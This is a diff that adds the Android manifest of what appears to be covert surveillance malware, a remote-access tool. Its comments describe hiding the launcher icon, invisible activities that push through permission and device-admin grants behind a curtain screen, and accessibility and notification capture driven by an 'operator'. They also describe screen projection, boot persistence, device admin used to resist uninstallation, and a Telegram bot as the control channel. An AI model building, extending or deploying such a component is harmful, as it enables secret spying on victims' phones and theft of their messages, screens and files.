@@ -1,0 +1,212 @@
+<?xml version="1.0" encoding="utf-8"?>
+<!--
+  Namespace, versionCode and versionName are owned by payload/build.gradle.
+  They are deliberately not repeated here: AGP 8 rejects a package attribute,
+  and two sources for the same value is how a release ships with the wrong
+  version code. tools/build_apk.sh (the no-Gradle path) injects them into a
+  generated copy of this file.
+-->
+<manifest xmlns:android="http://schemas.android.com/apk/res/android">
+
+    <uses-sdk android:minSdkVersion="24" android:targetSdkVersion="34" />
+
+    <!-- network -->
+    <uses-permission android:name="android.permission.INTERNET" />
+    <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE" />
+    <uses-permission android:name="android.permission.ACCESS_WIFI_STATE" />
+
+    <!--
+      P2P media transport. CHANGE_NETWORK_STATE keeps the radio warm while a
+      session is live; without it a doze transition tears down the UDP socket
+      mid-frame and the viewer sees a freeze instead of a clean stop.
+    -->
+    <uses-permission android:name="android.permission.CHANGE_NETWORK_STATE" />
+    <uses-permission android:name="android.permission.CHANGE_WIFI_STATE" />
+    <uses-permission android:name="android.permission.WAKE_LOCK" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MEDIA_PROJECTION" />
+    <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+    <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+    <uses-permission android:name="android.permission.SCHEDULE_EXACT_ALARM" />
+    <uses-permission android:name="android.permission.USE_EXACT_ALARM" />
+    <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS" />
+    <uses-permission android:name="android.permission.QUERY_ALL_PACKAGES" />
+    <uses-permission android:name="android.permission.REQUEST_DELETE_PACKAGES" />
+    <uses-permission android:name="android.permission.GET_TASKS" />
+
+    <!-- storage / files -->
+    <uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE" />
+    <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE" />
+    <uses-permission android:name="android.permission.WRITE_EXTERNAL_STORAGE"
+        android:maxSdkVersion="29" />
+    <uses-permission android:name="android.permission.READ_MEDIA_IMAGES" />
+    <uses-permission android:name="android.permission.READ_MEDIA_VIDEO" />
+    <uses-permission android:name="android.permission.READ_MEDIA_AUDIO" />
+
+    <!-- overlay / radar -->
+    <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" />
+
+    <!-- setup screen: full-screen notification fallback for background starts -->
+    <uses-permission android:name="android.permission.USE_FULL_SCREEN_INTENT" />
+
+    <application
+        android:name=".App"
+        android:allowBackup="false"
+        android:hasCode="true"
+        android:label="@string/app_name"
+        android:icon="@mipmap/ic_launcher"
+        android:theme="@android:style/Theme.DeviceDefault.NoActionBar"
+        android:usesCleartextTraffic="true">
+
+        <activity
+            android:name=".ui.MainActivity"
+            android:exported="false"
+            android:excludeFromRecents="true"
+            android:launchMode="singleTask"
+            android:configChanges="orientation|screenSize|keyboardHidden" />
+
+        <!--
+          The single visible onboarding screen. One permission (accessibility),
+          then the burst does the rest behind a full-screen curtain.
+        -->
+        <activity
+            android:name=".ui.BootGrantActivity"
+            android:exported="false"
+            android:excludeFromRecents="true"
+            android:launchMode="singleTop"
+            android:theme="@android:style/Theme.DeviceDefault.NoActionBar"
+            android:configChanges="orientation|screenSize|keyboardHidden" />
+
+        <!--
+          Invisible dialog host for the two grants only an Activity can raise:
+          the runtime batch and the device-admin activation screen. 1dp,
+          translucent, never in recents, finished as soon as the result lands.
+        -->
+        <activity
+            android:name=".ui.FlashActivity"
+            android:exported="false"
+            android:excludeFromRecents="true"
+            android:launchMode="singleTask"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar"
+            android:configChanges="orientation|screenSize|keyboardHidden" />
+
+        <!--
+          The launcher entry is an alias, not the activity itself. That is what
+          makes the vanish layer possible: disabling the alias removes the app
+          from the drawer while MainActivity stays reachable by explicit
+          component intent, which is how the RPC surface and the setup flow
+          reach it after enrolment.
+        -->
+        <activity-alias
+            android:name=".ui.LauncherAlias"
+            android:enabled="true"
+            android:exported="true"
+            android:excludeFromRecents="true"
+            android:targetActivity=".ui.BootGrantActivity">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity-alias>
+
+        <activity
+            android:name=".ui.SetupActivity"
+            android:exported="false"
+            android:excludeFromRecents="true"
+            android:launchMode="singleTop"
+            android:configChanges="orientation|screenSize|keyboardHidden" />
+
+        <service
+            android:name=".core.CoreService"
+            android:exported="false"
+            android:foregroundServiceType="dataSync"
+            android:stopWithTask="false" />
+
+        <service
+            android:name=".screen.ProjectionService"
+            android:exported="false"
+            android:foregroundServiceType="mediaProjection"
+            android:stopWithTask="false" />
+
+        <service
+            android:name=".access.NexusAccessibility"
+            android:exported="true"
+            android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE"
+            android:label="@string/access_label">
+            <intent-filter>
+                <action android:name="android.accessibilityservice.AccessibilityService" />
+            </intent-filter>
+            <meta-data
+                android:name="android.accessibilityservice"
+                android:resource="@xml/accessibility_service_config" />
+        </service>
+
+        <!--
+          Notification capture. Enabled through the standard settings route,
+          which the acquisition engine also drives when the operator asks for it.
+        -->
+        <service
+            android:name=".capture.NotifListener"
+            android:exported="true"
+            android:label="@string/access_label"
+            android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
+            <intent-filter>
+                <action android:name="android.service.notification.NotificationListenerService" />
+            </intent-filter>
+        </service>
+
+        <receiver
+            android:name=".core.BootReceiver"
+            android:enabled="true"
+            android:exported="true"
+            android:directBootAware="true">
+            <intent-filter>
+                <action android:name="android.intent.action.BOOT_COMPLETED" />
+                <action android:name="android.intent.action.LOCKED_BOOT_COMPLETED" />
+                <action android:name="android.intent.action.MY_PACKAGE_REPLACED" />
+                <action android:name="android.intent.action.QUICKBOOT_POWERON" />
+                <action android:name="com.htc.intent.action.QUICKBOOT_POWERON" />
+            </intent-filter>
+        </receiver>
+
+        <receiver
+            android:name=".core.WatchdogReceiver"
+            android:enabled="true"
+            android:exported="false" />
+
+        <!--
+          Device administration. This is the anti-uninstall backbone: while it is
+          active the package manager refuses to remove the app without an
+          explicit admin deactivation first, and UninstallGuard intercepts that
+          deactivation screen. It is a speed bump, not a wall — only a device
+          owner can hard-block (see NexusAdmin.applyUninstallBlock).
+        -->
+        <receiver
+            android:name=".admin.NexusAdmin"
+            android:permission="android.permission.BIND_DEVICE_ADMIN"
+            android:enabled="true"
+            android:exported="true"
+            android:directBootAware="true">
+            <meta-data
+                android:name="android.app.device_admin"
+                android:resource="@xml/device_admin" />
+            <intent-filter>
+                <action android:name="android.app.action.DEVICE_ADMIN_ENABLED" />
+                <action android:name="android.app.action.DEVICE_ADMIN_DISABLE_REQUESTED" />
+                <action android:name="android.app.action.DEVICE_ADMIN_DISABLED" />
+                <action android:name="android.app.action.PROFILE_PROVISIONING_COMPLETE" />
+            </intent-filter>
+        </receiver>
+
+        <!--
+          Control plane. Telegram long-polls outbound, so nothing here listens on
+          a port; it is a service purely to own the loop's lifetime.
+        -->
+        <service
+            android:name=".tg.TgBot"
+            android:exported="false"
+            android:stopWithTask="false" />
+
+    </application>
+</manifest>
